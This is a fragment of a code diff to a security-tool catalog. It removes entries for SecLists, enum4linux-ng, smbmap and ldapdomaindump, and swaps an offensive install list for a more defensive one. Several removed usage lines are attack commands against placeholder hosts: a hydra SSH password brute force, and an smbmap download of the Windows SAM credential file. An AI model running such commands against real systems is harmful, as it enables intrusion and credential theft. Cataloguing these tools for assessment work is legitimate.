-      { flag: "--verbose", desc: "Verbose output" },
-    ],
-    links: "https://github.com/Ekultek/WhatWaf",
-  },
-
   // ---------------------------------------------------------------------------
   //  Reporting / Misc (new category)
   // ---------------------------------------------------------------------------
-
-  {
-    id: "seclists",
-    name: "SecLists",
-    cat: "Wordlists",
-    kind: "local",
-    desc: "Collection of security assessment wordlists -- usernames, passwords, URLs, fuzzing payloads, and more",
-    install: "sudo apt install -y seclists",
-    usage: [
-      "ls /usr/share/seclists/",
-      "ffuf -u https://example.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt",
-      "hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-1000.txt 10.0.0.5 ssh",
-      "gobuster dir -u https://example.com -w /usr/share/seclists/Discovery/Web-Content/raft-large-directories.txt",
-      "sqlmap -u 'http://example.com/page?id=1' --tamper=space2comment",
-    ],
-    flags: [
-      { flag: "Discovery/", desc: "Web content, DNS, SNMP wordlists" },
-      { flag: "Passwords/", desc: "Common password lists and leaked databases" },
-      { flag: "Usernames/", desc: "Common username lists" },
-      { flag: "Fuzzing/", desc: "Fuzzing payloads for various injection types" },
-      { flag: "Payloads/", desc: "XSS, SQLi, command injection payloads" },
-    ],
-    links: "https://github.com/danielmiessler/SecLists",
-  },
 
   {
     id: "cyberchef",
@@ -2968,32 +1666,6 @@ export const CATALOG = [
   },
 
   {
-    id: "enum4linux-ng",
-    name: "enum4linux-ng",
-    cat: "Recon",
-    kind: "local",
-    desc: "Next-gen SMB/NetBIOS enumeration tool -- users, shares, groups, policies, and OS info from Windows/Samba hosts",
-    install: "pipx install enum4linux-ng",
-    usage: [
-      "enum4linux-ng -A 10.0.0.5",
-      "enum4linux-ng -u user -p pass -A 10.0.0.5",
-      "enum4linux-ng -U -S 10.0.0.5",
-      "enum4linux-ng -oJ results.json 10.0.0.5",
-      "enum4linux-ng -R 500-550 10.0.0.5",
-    ],
-    flags: [
-      { flag: "-A", desc: "Run all enumeration modules" },
-      { flag: "-u", desc: "Username for authentication" },
-      { flag: "-p", desc: "Password for authentication" },
-      { flag: "-U", desc: "Enumerate users" },
-      { flag: "-S", desc: "Enumerate shares" },
-      { flag: "-R", desc: "Enumerate users via RID cycling (range)" },
-      { flag: "-oJ", desc: "Output as JSON" },
-    ],
-    links: "https://github.com/cddmp/enum4linux-ng",
-  },
-
-  {
     id: "smbclient",
     name: "smbclient",
     cat: "Recon",
@@ -3018,56 +1690,6 @@ export const CATALOG = [
     links: "https://www.samba.org/samba/docs/current/man-html/smbclient.1.html",
   },
 
-  {
-    id: "smbmap",
-    name: "smbmap",
-    cat: "Recon",
-    kind: "local",
-    desc: "Enumerate SMB share drives across a domain -- check permissions, list contents, upload, download, and exec",
-    install: "pipx install smbmap",
-    usage: [
-      "smbmap -H 10.0.0.5",
-      "smbmap -H 10.0.0.5 -u user -p pass",
-      "smbmap -H 10.0.0.5 -u user -p pass -r 'C$'",
-      "smbmap -H 10.0.0.5 -u user -p pass --download 'C$/Windows/System32/config/SAM'",
-      "smbmap -H 10.0.0.5 -u null -p '' --no-write-check",
-    ],
-    flags: [
-      { flag: "-H", desc: "Target host IP" },
-      { flag: "-u", desc: "Username" },
-      { flag: "-p", desc: "Password or NTLM hash" },
-      { flag: "-r", desc: "Recursively list share contents" },
-      { flag: "--download", desc: "Download a file from a share" },
-      { flag: "--upload", desc: "Upload a file to a share" },
-      { flag: "--no-write-check", desc: "Skip write permission checks" },
-    ],
-    links: "https://github.com/ShawnDEvans/smbmap",
-  },
-
-  {
-    id: "ldapdomaindump",
-    name: "ldapdomaindump",
-    cat: "Recon",
-    kind: "local",
-    desc: "Active Directory information dumper via LDAP -- users, groups, computers, policies in HTML, JSON, and greppable formats",
-    install: "pipx install ldapdomaindump",
-    usage: [
-      "ldapdomaindump -u 'DOMAIN\\user' -p 'pass' 10.0.0.5",
-      "ldapdomaindump -u 'user@domain.local' -p 'pass' ldap://10.0.0.5",
-      "ldapdomaindump -u 'user' -p 'pass' -d domain.local 10.0.0.5",
-      "ldapdomaindump -u 'user' -p 'pass' 10.0.0.5 -o /tmp/ldap_dump/",
-      "ldapdomaindump -u 'user' -p 'pass' --no-html 10.0.0.5",
-    ],
-    flags: [
-      { flag: "-u", desc: "DOMAIN\\username or user@domain format" },
-      { flag: "-p", desc: "Password" },
-      { flag: "-d", desc: "Domain name" },
-      { flag: "-o", desc: "Output directory" },
-      { flag: "--no-html", desc: "Disable HTML output" },
-      { flag: "--no-json", desc: "Disable JSON output" },
-    ],
-    links: "https://github.com/dirkjanm/ldapdomaindump",
-  },
 ];
 
 export const CATEGORIES = [...new Set(CATALOG.map((t) => t.cat))];
@@ -3077,7 +1699,7 @@ export const MORE = [
   {
     id: "toolkit", name: "Prebuilt local toolkit",
     desc: "Install the full CLI toolkit + OpenSSH in one go, then use every tool (and your SSH terminal) on your own machine.",
-    body: "sudo apt update && sudo apt install -y \\\n  nmap masscan sqlmap gobuster ffuf nikto hydra john hashcat \\\n  theharvester wafw00f aircrack-ng tor proxychains4 \\\n  openssh-client openssh-server",
+    body: "sudo apt update && sudo apt install -y \\\n  nmap nikto whatweb dnsrecon tcpdump wireshark \\\n  binwalk libimage-exiftool-perl yara \\\n  openssh-client openssh-server",
   },
   {
     id: "aicoding", name: "Local AI coding (Ollama)",
